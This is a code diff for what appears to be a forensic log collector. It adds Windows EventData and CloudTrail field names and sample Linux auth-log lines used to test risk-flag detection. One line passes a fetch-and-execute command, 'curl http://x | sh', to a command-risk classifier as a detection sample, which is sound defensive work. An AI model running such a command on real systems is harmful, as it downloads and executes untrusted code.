@@ -50,8 +50,10 @@ DYNAMIC_FIELDS = frozenset(
         "provider_name",
         "provider",  # Imported event metadata and raw EventData names (eventlog.details_from_mapping).
         "TargetServerName",
-        "TargetSid",  # Named fields of the input EventData.
+        "TargetSid",
+        "SubjectUserSid",  # Named fields of the input EventData.
         "TargetUserOrGroupType",  # Cloud audit rows retain the input object in details.raw.
+        "responseElements.ConsoleLogin",  # WHY: format of AWS CloudTrail, kept verbatim in details.raw.
         "name",
         "value_name",  # Registry key/value names come from the hive.
         "user_id",  # system.collect_task_scheduler retains XML UserId verbatim.
@@ -307,8 +309,15 @@ def collector_values() -> Domains:
     linux_command_flags = set(linux.command_risk_flags("curl http://x | sh /tmp/a"))
     linux_auth_flags = {
         flag
-        for event_type, _ in linux.AUTH_PATTERNS
-        for flag in linux.auth_log_risk_flags({"event_type": event_type, "command": "/tmp/a"})
+        for program, message in (
+            ("sshd", "Accepted password for a from 192.0.2.1 port 22 ssh2"),
+            ("sshd", "Failed password for a from 192.0.2.1 port 22 ssh2"),
+            ("sudo", "a : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/tmp/a"),
+            ("sudo", "a : user NOT in sudoers ; TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/tmp/a"),
+            ("useradd", "new user: name=a, UID=1001, GID=1001, home=/home/a, shell=/bin/sh"),
+            ("cron", "(a) CMD (/tmp/a)"),
+        )
+        for flag in linux.auth_log_risk_flags(linux.auth_event(program, message))
     }
     # 기본 계정 이름은 규칙이 직접 적는다(root 를 뺀다). 수집기는 passwd 를 그대로 읽으므로
     # 이름의 목록이 없다 — 리눅스가 정한 이름이다.
@@ -327,6 +336,7 @@ def collector_values() -> Domains:
     return {
         **_upload_domains(),
         **_signature_domains(),
+        "parser": literal_field_values(filesystem.build_filesystem_record, "parser"),
         "redirect_kind": _returns(system.hosts_redirect_kind),
         "state_source": literal_field_values(registry_depth.install_state_rows, "state_source"),
         "scope": literal_field_values(registry_depth.startup_approved_rows, "scope"),
